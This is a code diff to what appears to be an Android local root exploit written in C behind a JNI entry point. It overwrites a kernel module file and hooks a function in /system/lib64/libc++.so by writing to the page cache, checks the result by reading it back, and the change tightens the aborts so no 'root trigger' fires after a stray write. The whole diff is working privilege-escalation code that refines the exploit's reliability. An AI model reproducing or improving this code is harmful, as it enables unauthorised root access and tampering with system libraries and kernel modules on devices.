@@ -479,10 +479,14 @@ static int patch_ko(struct Reporter *reporter) {
      * (service never drains its encap socket): rewrite + re-verify until
      * clean, recomputing IVs from current content each round. */
     int round;
+    int verified = 0;
     for (round = 0; round < 5; round++) {
     REPORTLN("* patch #2 round %d (%s <- dirtyfrag.ko, %zu bytes)", round, libcxx_ko_target, ko_len_padded);
     ret = patch_file_cbc(libcxx_ko_target, ko_buf, ko_len_padded, 0, 1, reporter);
-    if (ret) REPORTLN("patch #2 failed: %d", ret);
+    if (ret) {
+        REPORTLN("patch #2 failed: %d", ret);
+        break;
+    }
     /* o1s verify: read back via bridge, memcmp against what we wrote */
     if (!ret) {
         size_t bad = 0;
@@ -500,12 +504,22 @@ static int patch_ko(struct Reporter *reporter) {
             }
         }
         REPORTLN("verify: %zu/%zu bad blocks", bad, ko_len_padded / 16);
-        if (!bad)
+        if (round == 0)
+            g_round0_bad += (int)bad;
+        if (!bad) {
+            verified = 1;
+            ret = 0;
             break;
+        }
+        ret = -1;
         usleep(200000);
     }
     }
     free(ko_buf);
+    if (!verified) {
+        REPORTLN("***ABORT***: vendor target did not pass readback verification");
+        return -1;
+    }
     return ret;
 }
 
@@ -677,6 +691,10 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
 
     int rc = 3;
     if (patch_ko(reporter)) goto done;
+    if (g_round0_bad != 0) {
+        REPORTLN("***ABORT***: page-cache write mismatch detected before hook patching");
+        goto done;
+    }
     if (patch_hook("/system/lib64/libc++.so",
                    "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
                    libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
@@ -684,15 +702,14 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
 
     rc = 2;
     usleep(500000);
-    /* o1s stray filter: round-0 mismatches mean splice blocks
-     * landed wrong (somewhere!); retries fix the TARGET files but the
-     * stray victims stay corrupt (zram BUG_ON #133-139 proven pattern).
-     * Abort disasters (>150 first-try bad blocks); the rest proceed at
-     * residual risk. This gate, not retries, decides trigger-worthiness.
+    /* Any round-0 mismatch means a splice write may have landed on a stray
+     * page. Retrying can repair the intended target, but cannot repair that
+     * stray victim. Never trigger root if the page-cache writes were not
+     * clean on their first pass.
      */
     REPORTLN("stray meter: %d round-0 bad blocks", g_round0_bad);
-    if (g_round0_bad > 150) {
-        REPORTLN("***ABORT***: page cache too confused (strays certain)");
+    if (g_round0_bad != 0) {
+        REPORTLN("***ABORT***: page-cache write mismatch detected; refusing root trigger");
         rc = 3;
         goto done;
     }
